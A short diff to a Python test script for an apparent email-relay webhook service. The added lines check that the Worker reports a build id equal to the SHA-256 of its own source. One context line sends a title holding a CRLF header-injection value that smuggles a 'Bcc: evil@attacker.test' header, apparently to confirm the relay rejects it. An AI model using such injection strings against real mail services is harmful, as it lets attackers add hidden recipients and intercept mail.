@@ -330,6 +330,9 @@ def main():
         print("calling")
         st, r = call(key, {"title": "备份完成\r\nBcc: evil@attacker.test", "body": "今天的备份已经做完\n共 3 个文件"})
         check(st == 200 and r.get("ok") is True and r.get("recipients") == 2 and r.get("remaining") == 2, f"a call with the key is taken ({st} {r})")
+        text = script.decode()
+        fn = text[text.index("const __webhook = ") + len("const __webhook = "):text.rindex(";\n\nconst __made = __webhook();")]
+        check(r.get("build") == hashlib.sha256(fn.encode()).hexdigest(), f"the Worker hashes its own text as the runtime holds it: the build id of worker.js ({r.get('build')})")
         check(len(Relay.got) == 1, f"one message reached the relay ({len(Relay.got)})")
         if Relay.got:
             m = Relay.got[0]
